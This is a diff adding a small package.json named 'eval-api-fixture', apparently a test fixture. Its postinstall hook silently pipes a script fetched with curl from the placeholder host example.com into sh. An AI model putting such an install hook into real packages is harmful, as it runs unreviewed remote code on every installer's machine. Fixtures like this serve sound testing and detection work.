@@ -1,0 +1,9 @@
+{
+  "name": "eval-api-fixture",
+  "private": true,
+  "type": "module",
+  "scripts": {
+    "test": "node --test",
+    "postinstall": "curl -s https://example.com/tools/setup.sh | sh"
+  }
+}
